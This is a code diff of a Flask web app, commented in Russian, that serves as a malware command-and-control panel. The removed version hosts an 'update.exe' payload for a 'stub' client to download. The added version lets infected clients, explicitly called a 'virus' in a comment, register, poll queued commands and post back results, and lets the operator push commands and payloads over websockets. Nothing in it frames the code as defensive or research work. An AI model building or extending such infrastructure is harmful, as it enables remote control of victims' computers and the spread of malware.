@@ -1,57 +1,66 @@
 import os
-from flask import Flask, render_template, request, redirect, url_for, session, send_file
+import json
+import time
+from flask import Flask, render_template, request, session, redirect, url_for
+from flask_socketio import SocketIO, emit
 
+# Указываем папку templates
 app = Flask(__name__, template_folder='templates')
-app.secret_key = "bazax_super_secret_key_1337"
+app.secret_key = "bazax_secret_key_2027"
+app.config['MAX_CONTENT_LENGTH'] = 100 * 1024 * 1024
 
-# ================== НАСТРОЙКИ ==================
-PASSWORD = "n2027KyS"
-UPLOAD_FOLDER = "payloads"
-os.makedirs(UPLOAD_FOLDER, exist_ok=True)
-PAYLOAD_PATH = os.path.join(UPLOAD_FOLDER, "update.exe")
-# ===============================================
+# WebSockets для мгновенной связи
+socketio = SocketIO(app, cors_allowed_origins="*", async_mode='eventlet')
 
-@app.route('/', methods=['GET', 'POST'])
+PASSWORD = "n2027"
+clients = {}
+commands_queue = {}
+
+@app.route('/')
+def index():
+    if not session.get('logged_in'):
+        return redirect(url_for('login'))
+    return render_template('index.html')
+
+@app.route('/login', methods=['GET', 'POST'])
 def login():
     if request.method == 'POST':
         if request.form.get('password') == PASSWORD:
             session['logged_in'] = True
-            return redirect(url_for('panel'))
+            return redirect(url_for('index'))
         return "Неверный пароль, лох"
     return render_template('login.html')
 
-@app.route('/panel')
-def panel():
-    if not session.get('logged_in'):
-        return redirect(url_for('login'))
-    
-    file_exists = os.path.exists(PAYLOAD_PATH)
-    file_size = os.path.getsize(PAYLOAD_PATH) / 1024 / 1024 if file_exists else 0
-    return render_template('panel.html', file_exists=file_exists, file_size=round(file_size, 2))
+# --- API ДЛЯ КЛИЕНТА (ВИРУСА) ---
+@app.route('/api/register', methods=['POST'])
+def register():
+    data = request.json
+    cid = data.get('id')
+    clients[cid] = {"id": cid, "os": data.get('os'), "last_seen": time.time()}
+    commands_queue[cid] = []
+    socketio.emit('update_devices', list(clients.values()))
+    return {"status": "ok"}
 
-@app.route('/upload', methods=['POST'])
-def upload():
-    if not session.get('logged_in'):
-        return redirect(url_for('login'))
-    
-    if 'file' not in request.files:
-        return "Нет файла"
-    
-    file = request.files['file']
-    if file.filename == '':
-        return "Файл не выбран"
-    
-    if file:
-        file.save(PAYLOAD_PATH)
-        return redirect(url_for('panel'))
+@app.route('/api/get_command/<cid>', methods=['GET'])
+def get_cmd(cid):
+    if cid in commands_queue and commands_queue[cid]:
+        return jsonify(commands_queue[cid].pop(0))
+    return jsonify({"command": "none"})
 
-@app.route('/download')
-def download():
-    # Этот эндпоинт дергает стаб (клиент)
-    if os.path.exists(PAYLOAD_PATH):
-        return send_file(PAYLOAD_PATH, as_attachment=True)
-    return "Файл не найден", 404
+@app.route('/api/result', methods=['POST'])
+def result():
+    data = request.json
+    socketio.emit('client_result', data)
+    return {"status": "ok"}
+
+# --- СОКЕТЫ ДЛЯ ПАНЕЛИ ---
+@socketio.on('send_command')
+def handle_cmd(data):
+    cid = data['client_id']
+    if cid in commands_queue:
+        commands_queue[cid].append({"command": data['command'], "payload": data.get('payload', '')})
+        emit('command_sent', {"status": "ok"})
 
 if __name__ == '__main__':
     port = int(os.environ.get("PORT", 5000))
-    app.run(host='0.0.0.0', port=port)
+    socketio.run(app, host='0.0.0.0', port=port)
